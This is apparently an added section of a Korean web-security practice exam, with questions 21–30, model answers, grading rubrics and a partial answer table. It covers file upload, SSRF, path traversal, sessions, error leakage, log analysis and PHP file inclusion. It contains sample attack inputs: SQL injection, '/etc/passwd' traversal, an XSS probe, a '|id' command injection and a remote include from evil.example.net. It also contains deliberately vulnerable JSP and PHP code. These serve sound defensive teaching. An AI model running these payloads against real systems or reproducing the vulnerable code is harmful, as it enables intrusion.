+  <div class="q-head"><span class="q-no">21</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">파일 업로드</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">파일 업로드 취약점으로 웹셸이 실행되려면 성립해야 하는 두 가지 조건을 쓰고, 각 조건을 끊는 대책을 두 가지 이상씩 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>조건 ① 서버에서 실행 가능한 파일(jsp, php, asp 등)이 업로드된다. 대책: 서버 측 확장자 허용 목록 검증(마지막 확장자를 소문자로 바꿔 비교), 파일 내용 검사(형식 해석·재인코딩), 크기 제한, 클라이언트가 보낸 Content-Type은 신뢰하지 않음.</li>
+    <li>조건 ② 업로드된 파일을 URL로 요청하면 서버가 실행한다. 대책: 웹 루트(Document Root) 밖에 저장, 저장 파일명을 서버가 난수로 생성(원래 이름은 DB에), 업로드 디렉터리의 스크립트 실행 권한 제거, 다운로드는 권한 확인 후 스크립트를 거쳐 <code>Content-Disposition: attachment</code>로 전송.</li>
+    </ul>
+    <p>채점 기준(10점): 조건 두 개 각 2점, 조건별 대책 각 3점(대책 하나당 1.5점, 최대 두 개). 확장자 "차단 목록"만 쓰면 해당 대책 0.5점.</p>
+    <p>해설: 웹셸(Web Shell)은 두 조건 중 하나만 끊어도 실행되지 않는다. 확장자 검증은 대체 확장자(<code>.phtml</code>, <code>.jspx</code>), 대소문자, 이중 확장자로 뚫리기 쉬우므로 조건 ②를 끊는 저장 방식이 더 확실한 방어다. 파일 업로드 취약점(File Upload Vulnerability)의 KISA(Korea Internet &amp; Security Agency) 소프트웨어 보안약점(Weakness) 항목명은 "위험한 형식 파일 업로드"다(개념편 7절, 그림 K11-12·K11-13).</p>
+  </details>
+</section>
+
+<section class="q" id="q22">
+  <div class="q-head"><span class="q-no">22</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">SSRF</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">사용자가 입력한 URL의 내용을 서버가 가져와 보여 주는 기능의 SSRF 대응 방안을 네 가지 쓰고, "127.0.0.1"·"localhost" 문자열을 막는 필터만으로 부족한 이유를 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 대응: ① 업무상 필요한 도메인·IP만 허용하는 허용 목록 ② 이름을 해석한 IP가 루프백(Loopback, 127.0.0.0/8)·사설 대역(10/8, 172.16/12, 192.168/16)·링크 로컬(169.254/16)이면 거부하고, 검사한 그 IP로 접속 ③ http·https 외의 스킴(file 등) 차단 ④ 리다이렉트 자동 추적 금지 ⑤ 웹 서버에서 내부망으로 나가는 연결을 방화벽(Firewall)으로 제한하고, 클라우드 메타데이터는 토큰을 요구하는 방식으로 전환. 부족한 이유: 같은 주소를 10진수(2130706433)·16진수(0x7f000001)·축약(127.1) 등 다른 표기로 쓰거나, 내부 IP로 해석되는 도메인, 외부 URL에서 내부 주소로의 리다이렉트를 쓰면 문자열 비교를 우회하므로, 판단은 문자열이 아니라 최종 해석된 IP로 해야 한다.</p>
+    <p>채점 기준(10점): 대응 방안 하나당 1.5점(최대 네 개, 6점), 부족한 이유 4점(우회 표기 2점, "해석된 IP로 판단" 2점).</p>
+    <p>해설: 검사할 때와 접속할 때 도메인 이름을 DNS(Domain Name System)로 따로 해석하면 그 사이에 결과가 바뀌는 DNS 재바인딩(DNS Rebinding)에 당하므로, 검사한 IP 자체로 접속한다(개념편 5절 심화).</p>
+  </details>
+</section>
+
+<section class="q" id="q23">
+  <div class="q-head"><span class="q-no">23</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">경로 조작</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">파일 다운로드 기능의 경로 조작 대책으로 "정규화 후 검증"을 하라고 한다. 그 의미를 설명하고, 다음 검사 코드가 가진 문제점을 쓰시오.</p>
+  <pre><code>String path = "/var/www/app/files/" + request.getParameter("file");
+if (!path.contains("../")) { send(new File(path)); }</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 정규화 후 검증이란 입력을 실제로 사용할 마지막 형태, 곧 URL 디코딩을 마치고 <code>..</code>·심볼릭 링크(Symbolic Link)를 모두 풀어 얻은 실제 절대 경로로 바꾼 다음, 그 경로가 허용된 기준 디렉터리 안에 있는지를 검사하는 것이다. 제시된 코드는 정규화 전 문자열에서 <code>../</code>만 찾으므로 ① 윈도우 구분자 <code>..\</code> ② 검사 뒤에 다시 디코딩되는 인코딩 표기 ③ 기준 디렉터리 안에 심어 둔 심볼릭 링크 등을 막지 못하고, 기준 디렉터리 밖인지 여부를 전혀 확인하지 않는다. 바른 방식은 <code>Paths.get(base).resolve(file).toRealPath()</code>처럼 실제 경로를 구한 뒤 <code>startsWith(base)</code>로 경로 단위 비교를 하거나, 파일을 식별 번호로 지정해 경로를 서버가 정하는 것이다.</p>
+    <p>채점 기준(10점): 정규화 후 검증의 의미 4점(마지막 형태로 변환 2, 기준 디렉터리 안인지 검사 2), 코드의 문제점 4점(우회 예 하나당 1점, 최대 2점 + 범위 검사 부재 2점), 바른 방식 2점.</p>
+    <p>해설: 문자열 접두어 비교를 쓸 때는 <code>/var/www/app/files2</code>도 통과하지 않도록 끝에 구분자를 붙인다. 자바의 <code>Path.startsWith</code>는 디렉터리 이름 단위로 비교하므로 이 함정이 없다(개념편 8절 심화).</p>
+  </details>
+</section>
+
+<section class="q" id="q24">
+  <div class="q-head"><span class="q-no">24</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">세션</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">웹 애플리케이션의 세션 관리를 점검할 때 확인할 항목을 세션 ID의 생성·전달·갱신·만료 네 단계로 나누어 단계별로 한 가지 이상 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>생성: 세션 ID가 CSPRNG(Cryptographically Secure PRNG)로 만든 난수여서 순번·시각·사용자 정보 같은 규칙이 없고 추측이 불가능한가(세션 예측).</li>
+    <li>전달: 쿠키로만 전달하고 URL에 싣지 않는가, 쿠키에 Secure·HttpOnly·SameSite 속성이 있는가, 전 구간 HTTPS인가.</li>
+    <li>갱신: 로그인 성공·권한 변경 시 기존 세션을 무효화하고 새 ID를 발급하는가(세션 고정).</li>
+    <li>만료: 일정 시간 요청이 없으면 끝나는 유휴 만료와 절대 만료 시간이 있는가, 로그아웃 시 서버 쪽 세션을 폐기해 옛 ID로 재접근이 안 되는가(불충분한 세션 만료).</li>
+    </ul>
+    <p>채점 기준(8점): 단계당 2점. 단계와 항목이 어긋나면(예: "HttpOnly"를 갱신에 씀) 그 단계 0점.</p>
+    <p>해설: 세션 ID는 사실상 로그인이 끝난 비밀번호다. 안전성은 길이가 아니라 엔트로피(Entropy)로 판단하며, 긴 값이라도 "아이디+시각"을 인코딩한 것이면 예측된다(개념편 11절, 그림 K11-17).</p>
+  </details>
+</section>
+
+<section class="q" id="q25">
+  <div class="q-head"><span class="q-no">25</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">정보 누출</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">작은따옴표 하나를 넣은 요청에 DBMS 오류 문구와 스택 트레이스, WAS 버전이 화면에 출력되었다. 이것이 위험한 이유를 두 가지 쓰고, Java 웹 애플리케이션(web.xml)과 PHP(php.ini)에서의 조치 설정을 각각 쓰시오.</p>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 위험: ① DBMS 종류와 입력이 SQL 문장에 결합된다는 사실이 드러나 SQL 인젝션의 근거와 공격 문법을 제공한다. ② 내부 클래스 구조와 사용 기술(Spring 등), WAS(Web Application Server) 제품·버전이 드러나 알려진 취약점(Vulnerability)을 골라 공격할 수 있다. 조치: web.xml에 <code>&lt;error-page&gt;</code>로 404·500 상태 코드(Status Code)와 <code>java.lang.Throwable</code> 예외를 공통 오류 화면으로 지정한다. php.ini에서 <code>display_errors = Off</code>, <code>log_errors = On</code>(오류는 서버 로그에만), 필요하면 <code>expose_php = Off</code>.</p>
+    <p>채점 기준(8점): 위험 두 가지 각 2점, 설정 각 2점(web.xml은 error-page, PHP는 display_errors=Off가 있어야 만점).</p>
+    <p>해설: 오류 숨김은 정보 누출 대책이지 SQL 인젝션 대책이 아니다. 블라인드 기법은 오류 없이도 동작한다. 스택 트레이스(Stack Trace)는 서버 로그에만 남긴다(개념편 12절).</p>
+  </details>
+</section>
+
+<!-- ====================================================== 실무형 -->
+<h2 id="practice">실무형</h2>
+
+<section class="q" id="q26">
+  <div class="q-head"><span class="q-no">26</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">로그 분석</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">다음은 웹 서버 접근 로그의 일부다(앞의 번호는 설명용). 물음에 답하시오.</p>
+  <pre><code>1 203.0.113.7 - - [08/Dec/2026:10:15:01 +0900] "GET /goods/view?id=10 HTTP/1.1" 200 5120 "-" "Mozilla/5.0"
+2 203.0.113.7 - - [08/Dec/2026:10:15:09 +0900] "GET /goods/view?id=10%27 HTTP/1.1" 500 1402 "-" "Mozilla/5.0"
+3 203.0.113.7 - - [08/Dec/2026:10:15:20 +0900] "GET /goods/view?id=10%20AND%201%3D2 HTTP/1.1" 200 1830 "-" "Mozilla/5.0"
+4 203.0.113.7 - - [08/Dec/2026:10:16:02 +0900] "GET /download.jsp?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd HTTP/1.1" 200 2381 "-" "Mozilla/5.0"
+5 203.0.113.7 - - [08/Dec/2026:10:16:40 +0900] "GET /search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E HTTP/1.1" 200 4410 "-" "Mozilla/5.0"
+6 203.0.113.7 - - [08/Dec/2026:10:17:02 +0900] "GET /tools/ping.php?ip=127.0.0.1 HTTP/1.1" 200 540 "-" "Mozilla/5.0"
+7 203.0.113.7 - - [08/Dec/2026:10:17:15 +0900] "GET /tools/ping.php?ip=127.0.0.1%7Cid HTTP/1.1" 200 612 "-" "Mozilla/5.0"</code></pre>
+  <div class="q-box">
+  <p>(1) 2·3·4·5·7행의 요청 값을 URL 디코딩하고, 각각 어떤 공격 시도인지 쓰시오.</p>
+  <p>(2) 1~3행의 상태 코드와 응답 크기로 판단할 수 있는 것을 쓰시오.</p>
+  <p>(3) 5행만으로는 공격 성공 여부를 판단할 수 없는 이유와, 확인하려면 무엇을 봐야 하는지 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <figure class="fig">
+    <svg viewBox="0 0 720 230" role="img" xmlns="http://www.w3.org/2000/svg"><title>접근 로그 줄별 디코딩과 판정</title>
+    <rect x="10" y="10" width="700" height="30" rx="4" class="bx"/>
+    <text x="24" y="30" class="t-b">행</text><text x="70" y="30" class="t-b">디코딩한 입력</text><text x="420" y="30" class="t-b">공격 시도</text><text x="590" y="30" class="t-b">로그로 본 결과</text>
+    <rect x="10" y="46" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="66">2</text><text x="70" y="66" class="t-m">id=10'</text><text x="420" y="66">SQL 인젝션</text><text x="590" y="66" class="t-s">500: 문법 깨짐</text>
+    <rect x="10" y="82" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="102">3</text><text x="70" y="102" class="t-m">id=10 AND 1=2</text><text x="420" y="102">SQL 인젝션</text><text x="590" y="102" class="t-s">크기 차이: 조건 평가</text>
+    <rect x="10" y="118" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="138">4</text><text x="70" y="138" class="t-m">file=../../../../etc/passwd</text><text x="420" y="138">경로 조작</text><text x="590" y="138" class="t-s">200: 성공 의심</text>
+    <rect x="10" y="154" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="174">5</text><text x="70" y="174" class="t-m">q=&lt;script&gt;alert(1)&lt;/script&gt;</text><text x="420" y="174">반사형 XSS</text><text x="590" y="174" class="t-s">응답 본문 확인 필요</text>
+    <rect x="10" y="190" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="210">7</text><text x="70" y="210" class="t-m">ip=127.0.0.1|id</text><text x="420" y="210">OS 명령 실행</text><text x="590" y="210" class="t-s">6행보다 72바이트 큼</text>
+    </svg>
+    <figcaption><b>그림 K11-P1</b> 26번의 줄별 판정. <code>%27</code>=작은따옴표, <code>%20</code>=공백, <code>%3D</code>=등호, <code>%2F</code>=슬래시, <code>%3C</code>·<code>%3E</code>=꺾쇠, <code>%7C</code>=파이프.</figcaption>
+    </figure>
+    <ul>
+    <li>(1) 그림 K11-P1과 같다. 7행의 <code>|</code>는 앞 명령의 출력을 뒤 명령으로 넘기는 파이프로, 결과적으로 <code>id</code>가 실행되어 그 출력이 응답에 나온다.</li>
+    <li>(2) 1행(정상) 5,120바이트, 3행(<code>AND 1=2</code>) 1,830바이트로 크기가 달라졌다. 입력한 조건이 SQL 질의에서 평가되었다는 뜻이므로 SQL 인젝션 취약 가능성이 높다. 2행의 500은 따옴표가 SQL 문법을 깨뜨렸다는 보조 근거다.</li>
+    <li>(3) 접근 로그에는 요청과 상태 코드·크기만 남고 응답 본문은 남지 않는다. XSS 성공은 응답 본문에 <code>&lt;script&gt;</code>가 인코딩 없이 나왔는지로 판단하므로, 같은 요청을 재현해 응답 본문을 보거나(또는 WAF·애플리케이션 로그) 출력 코드를 확인해야 한다. 200은 페이지가 정상 응답했다는 뜻일 뿐이다.</li>
+    </ul>
+    <p>채점 기준(12점): (1) 다섯 줄 각 1점(디코딩과 공격 이름이 모두 맞아야) 5점 (2) 크기 차이 → 조건 평가 → SQL 인젝션 3점 (3) 본문이 로그에 없음 2점 + 확인 방법 2점.</p>
+    <p>해설: 로그는 Combined 로그 형식(Combined Log Format)이다. 상태 코드 다음 숫자가 응답 크기, 그 뒤 두 개가 Referer와 User-Agent다. 4행의 200도 확정 근거는 아니다(파일이 없을 때도 200과 안내 화면을 주는 서버가 있다). 정상 다운로드 오류 응답의 크기와 비교하거나 재현해 본문을 확인한다. 웹 로그 분석 전반은 <a href="../concepts/k12-web-server-sec.html">K12</a>에서 다룬다.</p>
+  </details>
+</section>
+
+<section class="q" id="q27">
+  <div class="q-head"><span class="q-no">27</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">코드 진단</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">다음 JSP 게시글 보기 페이지에서 취약점 세 가지를 찾아 줄 번호와 이름을 쓰고, 고친 코드를 제시하시오.</p>
+  <pre><code> 1  &lt;%@ page contentType="text/html; charset=UTF-8" %&gt;
+ 2  &lt;%
+ 3    String no = request.getParameter("no");
+ 4    Statement st = conn.createStatement();
+ 5    ResultSet rs = st.executeQuery("SELECT title, content FROM board WHERE no = " + no);
+ 6    rs.next();
+ 7  %&gt;
+ 8  &lt;h2&gt;&lt;%= rs.getString("title") %&gt;&lt;/h2&gt;
+ 9  &lt;div&gt;&lt;%= rs.getString("content") %&gt;&lt;/div&gt;
+10  &lt;a href="list.jsp?page=&lt;%= request.getParameter("page") %&gt;"&gt;목록&lt;/a&gt;</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>3~5행: SQL 인젝션. <code>no</code>가 검증 없이 SQL 문자열에 결합되어 <code>Statement</code>로 실행된다. 숫자형이라 따옴표 없이 <code>no=1 OR 1=1</code>이 조건이 된다.</li>
+    <li>8~9행: 저장형 XSS(Stored XSS). DB에 저장된 제목·본문(다른 사용자가 등록한 값)이 인코딩 없이 출력된다.</li>
+    <li>10행: 반사형 XSS. 요청의 <code>page</code> 값이 <code>href</code> 속성 안에 인코딩 없이 반사되어, 큰따옴표로 속성을 닫고 이벤트 처리기를 덧붙일 수 있다.</li>
+    </ul>
+    <pre><code>&lt;%@ taglib prefix="c" uri="http://java.sun.com/jsp/jstl/core" %&gt;
+&lt;%
+  int no = Integer.parseInt(request.getParameter("no"));          // 숫자 검증
+  PreparedStatement ps = conn.prepareStatement(
+      "SELECT title, content FROM board WHERE no = ?");
+  ps.setInt(1, no);
+  ResultSet rs = ps.executeQuery();
+  if (!rs.next()) { response.sendError(404); return; }
+  pageContext.setAttribute("title", rs.getString("title"));
+  pageContext.setAttribute("content", rs.getString("content"));
+  String pg = request.getParameter("page");
+  pageContext.setAttribute("pg", (pg != null &amp;&amp; pg.matches("\\d{1,4}")) ? pg : "1");
+%&gt;
+&lt;h2&gt;&lt;c:out value="${title}"/&gt;&lt;/h2&gt;
+&lt;div&gt;&lt;c:out value="${content}"/&gt;&lt;/div&gt;
+&lt;a href="list.jsp?page=${pg}"&gt;목록&lt;/a&gt;</code></pre>
+    <p>채점 기준(12점): 취약점 세 개 각 2점(줄 번호와 이름이 모두 맞아야), 고친 코드 6점(Prepared Statement 2, 제목·본문 출력 인코딩 2, page 검증 또는 인코딩 2). 8~9행과 10행을 "XSS" 하나로 묶어 쓰면 4점 중 2점.</p>
+    <p>해설: 게시판 본문이 HTML 서식을 허용해야 한다면 전부 인코딩할 수 없으므로 허용 태그만 남기는 HTML 새니타이저(Sanitizer)를 쓴다. 10행처럼 숫자만 와야 하는 값은 형식 검증이 출력 인코딩보다 간단하고 확실하다. 마지막 줄의 <code>${pg}</code>는 숫자만 남긴 값이라 인코딩 없이 써도 된다. <code>rs.next()</code>의 결과를 확인하지 않으면 없는 글 번호에서 예외와 함께 스택 트레이스가 노출될 수 있으므로 404 처리도 함께 넣었다.</p>
+  </details>
+</section>
+
+<section class="q" id="q28">
+  <div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">파일 업로드</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">다음은 업로드 처리 코드와 진단 결과다. 물음에 답하시오.</p>
+  <pre><code> 1  Part part = request.getPart("file");
+ 2  if (!part.getContentType().startsWith("image/")) { response.sendError(400); return; }
+ 3  String name = part.getSubmittedFileName();
+ 4  part.write(getServletContext().getRealPath("/upload/") + name);
+
+[업로드 요청의 파일 부분]
+Content-Disposition: form-data; name="file"; filename="cmd.jsp"
+Content-Type: image/png
+
+[결과] GET /upload/cmd.jsp → 200, 시험 문자열 upload-test-7731 출력</code></pre>
+  <div class="q-box">
+  <p>(1) 2행의 검사가 통과된 이유를 쓰시오.</p>
+  <p>(2) 3~4행에서 웹셸 실행을 가능하게 만든 문제를 두 가지 쓰시오.</p>
+  <p>(3) 조치 방법을 네 가지 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>(1) <code>getContentType()</code>은 요청의 각 부분에 클라이언트가 적어 보낸 <code>Content-Type</code> 헤더 값이다. 공격자가 <code>image/png</code>라고 적으면 내용이 JSP여도 통과한다.</li>
+    <li>(2) ① 클라이언트가 보낸 파일 이름(<code>cmd.jsp</code>)과 확장자를 그대로 저장 이름으로 썼다. ② 저장 위치가 웹 애플리케이션의 <code>/upload/</code>, 곧 웹 루트 안이어서 URL로 요청하면 WAS가 JSP로 실행한다. (보너스: 이름에 <code>../</code>가 들어 있으면 다른 디렉터리에도 쓸 수 있다.)</li>
+    <li>(3) 서버 측 확장자 허용 목록 검증(마지막 확장자, 소문자 변환), 웹 루트 밖 저장, 저장 이름은 서버가 난수로 생성하고 원래 이름은 DB에 기록, 업로드 디렉터리 실행 권한 제거, 파일 크기 제한, 내용 검사(이미지 재인코딩), 다운로드는 권한 확인 후 <code>Content-Disposition: attachment</code>로 전송 가운데 네 가지.</li>
+    </ul>
+    <p>채점 기준(10점): (1) 2점("클라이언트가 정한 값"이 핵심) (2) 각 2점 (3) 한 가지당 1점. (3)에 "Content-Type 검사 강화", "클라이언트 스크립트로 확장자 검사"는 0점.</p>
+    <p>해설: 업로드 취약점의 두 성립 조건(실행 파일이 올라감, URL로 실행됨)을 모두 열어 둔 코드다. 2행을 확장자 허용 목록으로 바꾸는 것만으로는 대체 확장자·이중 확장자 위험이 남으므로, 저장 위치와 저장 이름을 바꿔 두 번째 조건을 끊는 것이 핵심이다(개념편 7절).</p>
+  </details>
+</section>
+
+<section class="q" id="q29">
+  <div class="q-head"><span class="q-no">29</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">세션</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">다음은 한 웹 서비스의 세션 진단 기록이다. 취약점을 세 가지 이상 찾아 근거와 함께 쓰고, 각각의 조치를 쓰시오.</p>
+  <pre><code>① 로그인 전 첫 응답
+   Set-Cookie: JSESSIONID=7A31C0D95E2B48F1A6C3D07E9B25F418; Path=/
+② 로그인 성공 응답(POST /login.do)
+   HTTP/1.1 302 Found
+   Location: /mypage.do;jsessionid=7A31C0D95E2B48F1A6C3D07E9B25F418
+   (Set-Cookie 헤더 없음)
+③ 로그아웃(GET /logout.do) 뒤, 복사해 둔 7A31C0D9… 값을 쿠키에 넣어 /mypage.do 요청
+   HTTP/1.1 200 OK  … 홍길동님의 회원 정보 …</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <div class="tbl-wrap">
+    <table>
+    <thead><tr><th>취약점</th><th>근거</th><th>조치</th></tr></thead>
+    <tbody>
+    <tr><td>세션 고정</td><td>①과 ②의 세션 ID가 같다. 로그인 시 재발급하지 않았다</td><td>인증 성공 시 기존 세션 <code>invalidate()</code> 후 새 세션 생성(또는 <code>changeSessionId()</code>)</td></tr>
+    <tr><td>쿠키 보호 속성 누락</td><td>①의 Set-Cookie에 Secure·HttpOnly(·SameSite)가 없다</td><td>web.xml <code>cookie-config</code>에 <code>http-only</code>, <code>secure</code> true, SameSite 설정</td></tr>
+    <tr><td>URL로 세션 ID 노출</td><td>②의 Location에 <code>;jsessionid=</code>가 붙었다. Referer·로그·북마크로 샌다</td><td><code>&lt;tracking-mode&gt;COOKIE&lt;/tracking-mode&gt;</code>로 URL 재작성 금지</td></tr>
+    <tr><td>불충분한 세션 만료</td><td>③ 로그아웃 뒤에도 옛 ID로 회원 정보가 보인다. 서버 세션이 살아 있다</td><td>로그아웃 시 <code>session.invalidate()</code>로 서버 세션 폐기, 유휴 만료(<code>session-timeout</code>) 설정</td></tr>
+    </tbody>
+    </table>
+    </div>
+    <p>채점 기준(12점): 취약점 하나당 근거 2점 + 조치 2점, 최대 세 개(네 개를 모두 맞게 써도 12점).</p>
+    <p>해설: 세 가지 문제가 겹치면 공격자는 자기가 받은 세션 ID를 URL에 넣어 피해자에게 보내고(세션 고정), 피해자가 로그인한 뒤 그 ID로 접속하며, 피해자가 로그아웃해도 계속 쓸 수 있다. 세션 하이재킹(Session Hijacking)과 달리 ID를 훔칠 필요가 없다는 점이 세션 고정의 특징이다(개념편 11절).</p>
+  </details>
+</section>
+
+<section class="q" id="q30">
+  <div class="q-head"><span class="q-no">30</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">파일 삽입</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">다음 PHP 코드와 서버의 php.ini 설정을 보고, 세 요청이 각각 성공하는지 판단해 이유를 쓰고, 조치 방법(코드와 설정)을 쓰시오.</p>
+  <pre><code>&lt;?php
+  $page = $_GET['page'] ?? 'home.php';
+  include($page);
+?&gt;
+
+; php.ini (현재 값)
+allow_url_fopen   = On
+allow_url_include = Off
+; open_basedir 지정 없음
+
+(가) GET /index.php?page=../../../../etc/passwd
+(나) GET /index.php?page=php://filter/convert.base64-encode/resource=config.php
+(다) GET /index.php?page=http://evil.example.net/t.txt</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>정답과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>(가) 성공. 서버 안의 파일을 포함하는 LFI이며, <code>open_basedir</code>가 없어 디렉터리 밖 파일도 열린다. PHP 코드가 아닌 파일은 내용이 그대로 출력된다.</li>
+    <li>(나) 성공. <code>php://filter</code>는 원격 URL이 아니라 PHP 내부 스트림이므로 <code>allow_url_include</code>가 Off여도 쓸 수 있다. <code>config.php</code>를 실행하지 않고 소스를 Base64로 출력하므로 DB 계정 등이 노출된다.</li>
+    <li>(다) 실패. 외부 URL을 include하는 RFI는 <code>allow_url_include = On</code>일 때만 성립한다. <code>allow_url_fopen = On</code>만으로는 include 계열의 원격 포함이 허용되지 않는다.</li>
+    <li>조치(코드): 입력을 파일 이름으로 쓰지 않고 키로만 쓴다. 예) <code>$pages = ['home'=&gt;'home.php','notice'=&gt;'notice.php']; include __DIR__.'/pages/'.($pages[$_GET['page'] ?? 'home'] ?? 'home.php');</code></li>
+    <li>조치(설정): <code>allow_url_include = Off</code> 유지, 원격 열기가 필요 없으면 <code>allow_url_fopen = Off</code>, <code>open_basedir</code>로 열 수 있는 디렉터리를 애플리케이션 경로로 제한.</li>
+    </ul>
+    <p>채점 기준(12점): (가)(나)(다) 판정과 이유 각 2점(판정만 맞으면 1점), 코드 조치 3점(허용 목록 방식이어야 만점, <code>../</code> 제거 필터만이면 1점), 설정 조치 3점.</p>
+    <p>해설: 파일 포함(File Inclusion)은 포함한 파일의 PHP 코드를 실행한다는 점에서 경로 조작과 다르다. 그래서 (가)·(나)처럼 읽기에 그치는 것 말고도, 업로드한 이미지 속에 숨긴 코드나 로그 파일에 기록된 코드를 포함시키면 코드 실행으로 이어진다. <code>open_basedir</code>는 피해 범위를 줄이는 보완책이고, 근본 대책은 포함 대상 허용 목록이다(개념편 9절, 그림 K11-15).</p>
+  </details>
+</section>
+
+<!-- ====================================================== 정답표 -->
+<h2 id="answers">빠른 정답표</h2>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th class="c">번호</th><th>유형</th><th>정답·핵심</th></tr></thead>
+<tbody>
+<tr><td class="c"><a href="#q01">01</a></td><td>단답</td><td>㉠ SQL 인젝션 ㉡ 블라인드(불리언 기반) SQL 인젝션</td></tr>
+<tr><td class="c"><a href="#q02">02</a></td><td>단답</td><td><code>${userId}</code> → <code>#{userId}</code></td></tr>
+<tr><td class="c"><a href="#q03">03</a></td><td>단답</td><td>㉠ prepareStatement ㉡ ?</td></tr>
+<tr><td class="c"><a href="#q04">04</a></td><td>단답</td><td>시간 기반 블라인드 SQL 인젝션</td></tr>
+<tr><td class="c"><a href="#q05">05</a></td><td>단답</td><td>㉠ 2 ㉡ 반사형 XSS</td></tr>
+<tr><td class="c"><a href="#q06">06</a></td><td>단답</td><td>㉠ DOM 기반 XSS ㉡ textContent</td></tr>
+<tr><td class="c"><a href="#q07">07</a></td><td>단답</td><td>ENT_QUOTES</td></tr>
+<tr><td class="c"><a href="#q08">08</a></td><td>단답</td><td>㉠ Secure ㉡ HttpOnly</td></tr>
+<tr><td class="c"><a href="#q09">09</a></td><td>단답</td><td>㉠ CSRF ㉡ CSRF 토큰 검증</td></tr>
+<tr><td class="c"><a href="#q10">10</a></td><td>단답</td><td>Strict</td></tr>
+<tr><td class="c"><a href="#q11">11</a></td><td>단답</td><td>SSRF</td></tr>
+<tr><td class="c"><a href="#q12">12</a></td><td>단답</td><td>127.0.0.1</td></tr>
+<tr><td class="c"><a href="#q13">13</a></td><td>단답</td><td>㉠ OS 명령 실행(명령 삽입) ㉡ ;</td></tr>
+<tr><td class="c"><a href="#q14">14</a></td><td>단답</td><td>escapeshellarg</td></tr>
+<tr><td class="c"><a href="#q15">15</a></td><td>단답</td><td>../../etc/passwd</td></tr>
+<tr><td class="c"><a href="#q16">16</a></td><td>단답</td><td>allow_url_include</td></tr>
+<tr><td class="c"><a href="#q17">17</a></td><td>단답</td><td>㉠ 세션 고정 ㉡ 로그인 성공 시 세션 무효화 후 새 ID 발급</td></tr>
+<tr><td class="c"><a href="#q18">18</a></td><td>단답</td><td>㉠ 분 ㉡ URL에 세션 ID를 붙이는 방식(URL 재작성)</td></tr>
+<tr><td class="c"><a href="#q19">19</a></td><td>서술</td><td>구조 먼저 확정·값은 나중에 바인딩 → 입력이 문법 불가. 바인딩 불가 자리는 허용 목록</td></tr>
+<tr><td class="c"><a href="#q20">20</a></td><td>서술</td><td>XSS=스크립트 실행, 응답 읽기 가능, 출력 인코딩 / CSRF=요청 위조, 응답 불필요, 토큰·재인증</td></tr>
+<tr><td class="c"><a href="#q21">21</a></td><td>서술</td><td>실행 파일 업로드 + URL로 실행 → 허용 목록·내용 검사 / 웹 루트 밖·난수 이름·실행 권한 제거</td></tr>
+<tr><td class="c"><a href="#q22">22</a></td><td>서술</td><td>허용 목록, 해석 IP 내부 대역 차단, 스킴 제한, 리다이렉트 금지, 출구 통제 / 우회 표기 때문에 해석된 IP로 판단</td></tr>
